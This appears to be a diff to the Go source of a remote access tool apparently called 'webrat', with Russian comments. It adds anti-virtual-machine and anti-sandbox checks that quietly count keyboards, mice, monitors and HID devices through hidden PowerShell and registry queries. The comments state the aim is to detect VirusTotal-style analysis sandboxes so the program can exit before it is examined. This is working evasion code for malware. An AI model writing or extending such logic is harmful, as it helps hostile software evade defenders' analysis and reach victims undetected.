@@ -493,10 +493,13 @@ func typeText(s string) {
 // ======================================================================
 //  АНТИ ВИРТУАЛ
 //  strong (4) — SMBIOS, BIOS, модель железа, диск, гостевые службы и
-//  дополнения, процессы дополнений, windows sandbox.
+//  дополнения, процессы дополнений, windows sandbox, отсутствие мыши,
+//  HID-устройств и монитора.
 //  weak (1) — мало ядер, мало памяти, hypervisor-бит, MAC гостевого OUI.
-//  Вердикт: strong >= 2 ИЛИ (strong >= 1 И сумма >= 6). Причина — в
-//  %TEMP%\webrat\vm.log.
+//  Нет ни клавиатуры, ни мыши — выход без подсчёта: так живут только
+//  серверные песочницы вроде вирус тотала.
+//  Вердикт: нет ввода ИЛИ strong >= 2 ИЛИ (strong >= 1 И сумма >= 6).
+//  Причина — в %TEMP%\webrat\vm.log.
 // ======================================================================
 
 const (
@@ -505,10 +508,11 @@ const (
 )
 
 type vmProbe struct {
-	strong int
-	weak   int
-	seen   map[string]bool
-	log    []string
+	strong    int
+	weak      int
+	inputless bool
+	seen      map[string]bool
+	log       []string
 }
 
 func (p *vmProbe) hit(class string, strong bool, format string, a ...any) {
@@ -626,6 +630,81 @@ func vmMac(s string) string {
 	return ""
 }
 
+type inputInfo struct {
+	keyboards int
+	mice      int
+	monitors  int
+	hid       int
+	ok        bool
+}
+
+var (
+	ioOnce  sync.Once
+	ioCache inputInfo
+)
+
+func regSubkeys(path string) int {
+	out, ok := hiddenOut(5*time.Second, "reg", "query", path)
+	if !ok {
+		return 0
+	}
+	n := 0
+	for _, l := range strings.Split(out, "\n") {
+		if strings.HasPrefix(strings.TrimSpace(l), "HKEY_") {
+			n++
+		}
+	}
+	return n
+}
+
+// сколько клавиатур, мышей, мониторов и HID-устройств видит система.
+// у живой машины всегда есть хотя бы что-то из этого, у песочницы — нет
+func inputDevicesRaw() inputInfo {
+	var in inputInfo
+	ps := `$k=@(Get-CimInstance Win32_Keyboard -EA SilentlyContinue).Count;` +
+		`$m=@(Get-CimInstance Win32_PointingDevice -EA SilentlyContinue).Count;` +
+		`$d=@(Get-CimInstance Win32_DesktopMonitor -EA SilentlyContinue).Count;` +
+		`$h=0;$p=0;` +
+		`try{ $h=@(Get-PnpDevice -Class HIDClass -Status OK -EA Stop).Count; $p=1 }catch{};` +
+		`"IO|$k|$m|$d|$h|$p"`
+	out, ok := hiddenOut(20*time.Second, "powershell", "-NoProfile", "-NonInteractive", "-Command", ps)
+	if ok {
+		for _, line := range strings.Split(out, "\n") {
+			line = strings.TrimSpace(line)
+			if !strings.HasPrefix(line, "IO|") {
+				continue
+			}
+			f := strings.Split(line, "|")
+			if len(f) < 6 {
+				continue
+			}
+			in.keyboards, _ = strconv.Atoi(f[1])
+			in.mice, _ = strconv.Atoi(f[2])
+			in.monitors, _ = strconv.Atoi(f[3])
+			in.hid, _ = strconv.Atoi(f[4])
+			if f[5] != "1" {
+				in.hid = regSubkeys(`SYSTEM\CurrentControlSet\Enum\HID`)
+			}
+			in.ok = true
+			break
+		}
+	}
+	if !in.ok {
+		// нет powershell или pnp — считаем по реестру, монитор не проверяем
+		in.keyboards = regSubkeys(`SYSTEM\CurrentControlSet\Enum\ACPI\PNP0303`)
+		in.mice = regSubkeys(`SYSTEM\CurrentControlSet\Enum\ACPI\PNP0F13`) + regSubkeys(`SYSTEM\CurrentControlSet\Enum\ACPI\PNP0F03`)
+		in.hid = regSubkeys(`SYSTEM\CurrentControlSet\Enum\HID`)
+		in.monitors = 1
+		in.ok = true
+	}
+	return in
+}
+
+func inputDevices() inputInfo {
+	ioOnce.Do(func() { ioCache = inputDevicesRaw() })
+	return ioCache
+}
+
 func vmProbeRun() *vmProbe {
 	p := &vmProbe{}
 
@@ -740,6 +819,25 @@ func vmProbeRun() *vmProbe {
 		p.hit("cpus", false, "логических ядер не больше двух (%d)", runtime.NumCPU())
 	}
 
+	io := inputDevices()
+	if io.ok {
+		if io.keyboards == 0 && io.mice == 0 {
+			p.hit("noinput", true, "нет ни клавиатуры, ни мыши — сервер вирус тотала")
+			p.inputless = true
+		} else if io.mice == 0 {
+			p.hit("nomouse", true, "не найдено ни одной мыши")
+		}
+		if io.hid == 0 {
+			p.hit("nohid", true, "нет ни одного HID-устройства")
+		}
+		if io.monitors == 0 {
+			p.hit("nomonitor", true, "нет ни одного монитора, вывод headless")
+		}
+		if io.mice == 0 && io.monitors == 0 {
+			p.inputless = true
+		}
+	}
+
 	return p
 }
 
@@ -760,7 +858,7 @@ func vmLogWrite(p *vmProbe, hit bool) {
 
 func vmHit() bool {
 	p := vmProbeRun()
-	hit := p.strong >= 2*vmStrongWeight || (p.strong >= vmStrongWeight && p.strong+p.weak >= vmThreshold)
+	hit := p.inputless || p.strong >= 2*vmStrongWeight || (p.strong >= vmStrongWeight && p.strong+p.weak >= vmThreshold)
 	vmLogWrite(p, hit)
 	return hit
 }
@@ -871,12 +969,28 @@ func sandboxFacts() (up int, procs int, apps int, vt bool) {
 		score++
 	}
 
+	io := inputDevices()
+	if io.ok {
+		if io.keyboards == 0 && io.mice == 0 {
+			score += 6
+		}
+		if io.monitors == 0 {
+			score += 3
+		}
+		if io.hid == 0 {
+			score += 2
+		}
+	}
+
 	switch {
 	case hex && score >= 4,
 		sb && score >= 4,
 		empty,
 		lu == "wdagutilityaccount",
 		score >= 9:
+		vt = true
+	}
+	if io.ok && io.keyboards == 0 && io.mice == 0 {
 		vt = true
 	}
 	return up, procs, apps, vt
